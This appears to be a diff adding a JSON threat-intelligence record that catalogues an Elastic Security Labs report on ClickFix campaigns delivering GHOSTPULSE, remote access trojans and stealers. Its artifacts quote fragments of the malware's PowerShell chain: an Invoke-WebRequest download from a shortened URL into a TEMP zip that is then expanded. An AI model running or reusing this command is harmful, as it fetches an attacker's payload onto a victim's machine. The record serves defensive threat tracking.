@@ -1,0 +1,26 @@
+{
+ "id": "2025-06-18-elastic-labs-a-wretch-client-from-clickfix-deception-to-information-stealer",
+ "source": "elastic-labs",
+ "sourceName": "Elastic Security Labs",
+ "title": "A Wretch Client: From ClickFix deception to information stealer deployment",
+ "url": "https://www.elastic.co/security-labs/threat-command/a-wretch-client",
+ "published": "2025-06-18",
+ "summary": "Elastic Security Labs detected a surge in ClickFix campaigns, using GHOSTPULSE to deploy Remote Access Trojans and data-stealing malware.",
+ "techniques": [],
+ "cves": [],
+ "queries": [],
+ "artifacts": [
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "Invoke-WebRequest -Uri \"https://bitly.cx/iddD\" -OutFile",
+   "section": "Technical analysis of the infection"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "\"$env:TEMP\\ComponentStyle.zip\"; Expand-Archive -Path",
+   "section": "Technical analysis of the infection"
+  }
+ ]
+}
